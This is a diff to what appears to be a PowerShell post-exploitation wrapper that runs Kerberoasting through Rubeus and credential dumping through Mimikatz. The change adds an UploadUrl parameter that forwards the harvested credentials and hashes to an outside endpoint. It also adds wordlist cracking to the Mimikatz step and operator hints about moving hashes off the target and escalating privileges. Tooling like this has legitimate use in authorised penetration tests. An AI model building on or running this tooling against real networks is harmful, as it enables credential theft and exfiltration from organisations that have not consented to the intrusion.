@@ -27,6 +27,7 @@ param(
     [switch]$Auto,
     [switch]$NoColor,
     [string]$Wordlist,
+    [string]$UploadUrl,
     [string]$OutDir = "."
 )
 
@@ -121,6 +122,7 @@ if ($RoastScript) {
     $roastCommon = @{}
     if ($RubeusPath) { $roastCommon.RubeusPath = $RubeusPath }
     if ($NoColor)    { $roastCommon.NoColor = $true }
+    if ($UploadUrl)  { $roastCommon.UploadUrl = $UploadUrl }
 
     try {
         & $RoastScript @roastCommon -Scope stats -Auto
@@ -180,13 +182,19 @@ if ($KatzScript) {
             Write-Host (DIM "  No cracked creds yet either. Next moves, cheapest first:")
             Write-Host "    1. $(DIM "whoami /priv   -- look for SeImpersonate/SeBackup/SeDebug etc.")"
             Write-Host "    2. $(DIM "Run markpeas-win.ps1 if it's on this box -- ranked local privesc enumeration.")"
-            Write-Host "    3. $(DIM "Re-try Step 1 with a wordlist to actually crack any hashes found: -Wordlist rockyou.txt")"
+            if ($roastRan) {
+                Write-Host "    3. $(DIM "Nothing cracked yet from Step 1 -- markroast already printed the exact transfer/crack command above, since hashcat is rarely on the target itself.")"
+            } else {
+                Write-Host "    3. $(DIM "Re-run Step 1 with -Wordlist <path> if hashcat IS on this box, otherwise it'll tell you how to transfer the hashes off-target.")"
+            }
         }
     } else {
         $katzRan = $true
         $katzSplat = @{ Module = "all"; Json = $katzJson }
         if ($MimikatzPath) { $katzSplat.MimikatzPath = $MimikatzPath }
         if ($NoColor)      { $katzSplat.NoColor = $true }
+        if ($UploadUrl)    { $katzSplat.UploadUrl = $UploadUrl }
+        if ($Wordlist)     { $katzSplat.Wordlist = $Wordlist }
         try {
             & $KatzScript @katzSplat -Auto
         } catch {
